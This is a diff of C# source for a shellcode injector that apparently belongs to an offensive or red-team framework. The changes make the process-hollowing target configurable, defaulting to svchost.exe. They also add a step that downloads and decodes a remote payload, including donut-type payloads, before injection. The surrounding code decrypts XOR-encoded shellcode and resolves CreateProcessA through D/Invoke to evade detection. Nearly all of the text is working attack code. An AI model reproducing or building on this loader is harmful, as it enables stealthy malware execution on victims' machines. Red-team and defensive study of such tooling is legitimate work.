@@ -73,14 +73,30 @@ namespace Injection
             public IntPtr MoreReserved;
         }
 
-        private byte[] payload;
+        private string defaultProcess = "C:\\Windows\\System32\\svchost.exe";
 
+        private string targetProcess = "";
         public override void Inject<T, U>(EncryptedPayload<T,U> encryptedPayload)
         {
             this.payload = CustomDecoder.DecryptRollingXORMultiSeed(encryptedPayload.shellcode, encryptedPayload.ivSeed);
         }
         public override void run()
         {
+            if (string.IsNullOrEmpty(this.targetProcess))
+            {
+                this.targetProcess = this.defaultProcess;
+            }
+
+            if (this.payload == null || this.payload.Length == 0 || this.payloadType == "donut")
+            {
+                if (!DownloadPayload())
+                {
+                    return;
+                }
+                this.payload = GetDecodedPayload();
+            }
+
+            Console.WriteLine("Starting injection using Process Hollowing on " + this.targetProcess);
             IntPtr pCreateProcess = CoreDInvoke.GetNativeFunctionPointer("kernel32.dll", "CreateProcessA");
             CreateProcessDelegate CreateProcess = (CreateProcessDelegate)Marshal.GetDelegateForFunctionPointer(pCreateProcess, typeof(CreateProcessDelegate));
 
@@ -99,7 +115,7 @@ namespace Injection
             STARTUPINFO si = new STARTUPINFO();
             PROCESS_INFORMATION pi = new PROCESS_INFORMATION();
 
-            bool res = CreateProcess(null, "C:\\Windows\\System32\\svchost.exe", IntPtr.Zero, 
+            bool res = CreateProcess(null, this.targetProcess, IntPtr.Zero, 
             IntPtr.Zero, false, 0x4, IntPtr.Zero, null, ref si, out pi);
 
             PROCESS_BASIC_INFORMATION bi = new PROCESS_BASIC_INFORMATION();
